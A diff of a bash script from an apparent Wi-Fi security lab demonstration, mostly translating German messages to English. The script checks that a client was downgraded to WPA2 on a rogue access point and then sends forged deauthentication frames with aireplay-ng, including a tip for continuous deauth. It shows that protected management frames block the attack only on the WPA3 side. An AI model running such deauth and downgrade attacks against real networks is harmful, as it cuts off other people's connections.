@@ -9,21 +9,21 @@
 # Voraussetzung: der Client haengt bereits per WPA2 am Rogue-AP (Kanal 6),
 # d.h. STAGE 4 (Downgrade) wurde vorher erfolgreich ausgefuehrt.
 #
-# Kernaussage fuer den Vortrag:
-#   PMF ist der Waechter gegen gefaelschte Deauths. Im Transition Mode schlaeft
-#   er auf der WPA2-Seite (Rogue: ieee80211w=0) -> genau dort trifft der Angriff.
+# Kernaussage: PMF ist der Waechter gegen gefaelschte Deauths. Im Transition
+# Mode schlaeft er auf der WPA2-Seite (Rogue: ieee80211w=0) -> genau dort trifft
+# der Angriff.
 set -euo pipefail
 source "$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)/lib.sh"
 need_root
 
-banner "STAGE 4b — Gegenprobe: Deauth gegen WPA2-Client (ohne PMF) TRIFFT"
+banner "STAGE 4b — Counter-test: deauth against WPA2 client (no PMF) HITS"
 
 TGT_BSSID=$(mac_in_ns "$NS_TGT" "$IF_TGT")
 ROGUE_BSSID=$(mac_in_ns "$NS_ROGUE" "$IF_ROGUE")
 CLI_MAC=$(mac_in_ns "$NS_CLI" "$IF_CLI")
 
-echo "[*] Rogue-AP (nur WPA2, kein PMF): $ROGUE_BSSID (Kanal $CH_ROGUE)"
-echo "[*] Client                       : $CLI_MAC"
+echo "[*] Rogue AP (WPA2 only, no PMF): $ROGUE_BSSID (channel $CH_ROGUE)"
+echo "[*] Client                      : $CLI_MAC"
 echo
 
 # --- Vorbedingung pruefen: Client MUSS am Rogue (WPA2) haengen ---------------
@@ -31,34 +31,34 @@ bssid_before=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null |
 km_before=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^key_mgmt=//p')
 state_before=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^wpa_state=//p')
 
-echo "[*] Client-Zustand VOR dem Deauth:"
+echo "[*] Client state BEFORE the deauth:"
 client_status
 echo
 
 if [[ "${bssid_before,,}" != "${ROGUE_BSSID,,}" || "$state_before" != "COMPLETED" ]]; then
-  echo "[!] Der Client haengt NICHT (verbunden) am Rogue-AP."
-  echo "    Erwartet: bssid=$ROGUE_BSSID, wpa_state=COMPLETED"
-  echo "    Gefunden: bssid=$bssid_before, wpa_state=$state_before"
+  echo "[!] The client is NOT connected to the rogue AP."
+  echo "    Expected: bssid=$ROGUE_BSSID, wpa_state=COMPLETED"
+  echo "    Found   : bssid=$bssid_before, wpa_state=$state_before"
   echo
-  echo "    -> Bitte zuerst 'sudo ./04_downgrade.sh' laufen lassen (Client auf WPA2 bringen),"
-  echo "       dann diese Gegenprobe erneut starten."
+  echo "    -> Please run 'sudo ./04_downgrade.sh' first (bring the client onto WPA2),"
+  echo "       then start this counter-test again."
   exit 1
 fi
 
 if [[ "$km_before" != "WPA-PSK" && "$km_before" != "WPA2-PSK" ]]; then
-  echo "[!] key_mgmt=$km_before (erwartet WPA-PSK/WPA2-PSK). Der Client scheint nicht per WPA2 verbunden."
-  echo "    -> Erst Downgrade (Stage 4) ausfuehren."
+  echo "[!] key_mgmt=$km_before (expected WPA-PSK/WPA2-PSK). The client does not seem connected via WPA2."
+  echo "    -> Run the downgrade (stage 4) first."
   exit 1
 fi
 
-echo "[+] Vorbedingung ok: Client ist per WPA2 am Rogue verbunden (key_mgmt=$km_before)."
+echo "[+] Precondition ok: client is connected via WPA2 at the rogue (key_mgmt=$km_before)."
 echo
 
 # --- Kontroll-Check: der Monitor muss auf Kanal 6 (Rogue) stehen ------------
 mon_ch=$(ip netns exec "$NS_ATK" iw dev "$IF_MON2" info 2>/dev/null | sed -n 's/.*channel \([0-9]\+\).*/\1/p')
-echo "[*] Monitor $IF_MON2 steht auf Kanal: ${mon_ch:-unbekannt} (erwartet $CH_ROGUE)."
+echo "[*] Monitor $IF_MON2 is on channel: ${mon_ch:-unknown} (expected $CH_ROGUE)."
 if [[ "${mon_ch:-}" != "$CH_ROGUE" ]]; then
-  echo "[!] $IF_MON2 ist nicht auf Kanal $CH_ROGUE. Setze Kanal ..."
+  echo "[!] $IF_MON2 is not on channel $CH_ROGUE. Setting channel ..."
   ip netns exec "$NS_ATK" iw dev "$IF_MON2" set channel "$CH_ROGUE" 2>/dev/null || true
 fi
 echo
@@ -67,8 +67,8 @@ echo
 # WICHTIG: ueber IF_MON2 (Kanal 6, wo der Rogue sitzt), NICHT IF_MON1 (Kanal 1).
 # Der Rogue laeuft mit ieee80211w=0 -> die Deauths sind NICHT geschuetzt und
 # werden vom Client akzeptiert.
-echo "[*] Feuere dieselben gefaelschten Deauth-Frames wie in Akt 2 --"
-echo "    diesmal aber gegen die WPA2-Verbindung am Rogue (Kanal $CH_ROGUE) ..."
+echo "[*] Firing the same forged deauth frames as in Act 2 --"
+echo "    this time against the WPA2 connection at the rogue (channel $CH_ROGUE) ..."
 ip netns exec "$NS_ATK" aireplay-ng --deauth 10 \
     -a "$ROGUE_BSSID" -c "$CLI_MAC" \
     -D --ignore-negative-one "$IF_MON2" || true
@@ -77,7 +77,7 @@ sleep 3
 
 # --- Zustand nachher: hat der Deauth getroffen? -----------------------------
 echo
-echo "[+] Client-Zustand NACH dem Deauth:"
+echo "[+] Client state AFTER the deauth:"
 client_status
 echo
 bssid_after=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^bssid=//p')
@@ -85,36 +85,31 @@ state_after=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | 
 
 echo "-----------------------------------------------------------------------------------"
 if [[ "$state_after" != "COMPLETED" ]]; then
-  echo "[+] DEAUTH HAT GETROFFEN: wpa_state=$state_after (vorher COMPLETED)."
-  echo "    Der ungeschuetzte Deauth wurde AKZEPTIERT -> der Client wurde getrennt."
-  echo "    => Gegenbeweis zu Akt 3: OHNE PMF (WPA2-Seite) wirkt der Angriff."
+  echo "[+] DEAUTH HIT: wpa_state=$state_after (was COMPLETED)."
+  echo "    The unprotected deauth was ACCEPTED -> the client was disconnected."
+  echo "    => Counter-proof to Act 3: WITHOUT PMF (WPA2 side) the attack works."
 elif [[ "${bssid_after,,}" != "${bssid_before,,}" ]]; then
-  echo "[+] DEAUTH HAT GEWIRKT: Der Client hat das BSSID gewechselt"
-  echo "    (vorher $bssid_before -> jetzt $bssid_after)."
-  echo "    Der ungeschuetzte Deauth hat eine Neu-Assoziation ausgeloest."
-  echo "    => Gegenbeweis zu Akt 3: OHNE PMF wirkt der Angriff."
+  echo "[+] DEAUTH WORKED: the client changed BSSID"
+  echo "    (was $bssid_before -> now $bssid_after)."
+  echo "    The unprotected deauth triggered a re-association."
+  echo "    => Counter-proof to Act 3: WITHOUT PMF the attack works."
 else
-  echo "[i] Client noch/wieder COMPLETED am selben BSSID ($bssid_after)."
-  echo "    Hinweis: wpa_supplicant reassoziiert nach einem akzeptierten Deauth oft"
-  echo "    SEHR schnell wieder (dieselbe SSID ist ja weiter da). Der Treffer ist dann"
-  echo "    nur kurz sichtbar. Fuer den Beweis in Wireshark zaehlt, dass die Deauth-"
-  echo "    Frames auf Kanal $CH_ROGUE liegen UND der Client daraufhin einen NEUEN"
-  echo "    4-Way-Handshake faehrt (im Gegensatz zur SAE-Seite, wo nichts passiert)."
+  echo "[i] Client still/again COMPLETED at the same BSSID ($bssid_after)."
+  echo "    Note: wpa_supplicant often re-associates VERY quickly after an accepted"
+  echo "    deauth (the same SSID is still there). The hit is then only briefly visible."
+  echo "    For the pcap proof what matters is that the deauth frames are on channel"
+  echo "    $CH_ROGUE AND the client subsequently runs a NEW 4-way handshake (unlike"
+  echo "    the SAE side, where nothing happens)."
   echo
-  echo "    Tipp: mehr Deauths (z.B. --deauth 0 fuer Dauerfeuer, mit Strg-C stoppen)"
-  echo "    zeigen die Trennung deutlicher; fuer die reine pcap-Auswertung reicht dies."
+  echo "    Tip: more deauths (e.g. --deauth 0 for continuous fire, stop with Ctrl-C)"
+  echo "    show the disconnect more clearly; for the pure pcap analysis this is enough."
 fi
 echo "-----------------------------------------------------------------------------------"
 echo
 
-echo "[i] Fuer den Vortrag der Dreiklang (alle drei Frames aus den pcaps):"
-echo "    1) Deauth gegen SAE (Kanal $CH_TARGET) -> Client bleibt COMPLETED (PMF schuetzt)."
-echo "    2) Downgrade -> WPA2-Assoziation am Rogue (Kanal $CH_ROGUE)."
-echo "    3) Deauth gegen WPA2 (Kanal $CH_ROGUE) -> Client wird getrennt (kein PMF)."
-echo
-echo "    Auswertung der Deauths auf Kanal $CH_ROGUE:"
+echo "    Analysis of the deauths on channel $CH_ROGUE:"
 echo "      tshark -r $CAP_CH6 -Y \"wlan.fc.type_subtype==0x0c\" | wc -l"
 echo
-echo "    Danach ggf. Baseline wiederherstellen fuer Stage 5:"
-echo "      sudo ./03_baseline_sae.sh"
-echo "    Weiter mit: sudo ./05_pmf_contrast.sh"
+echo "    Afterwards, restore the baseline for stage 5 if needed:"
+echo "      sudo ./04c_reset_dual.sh"
+echo "    Continue with: sudo ./05_pmf_contrast.sh"
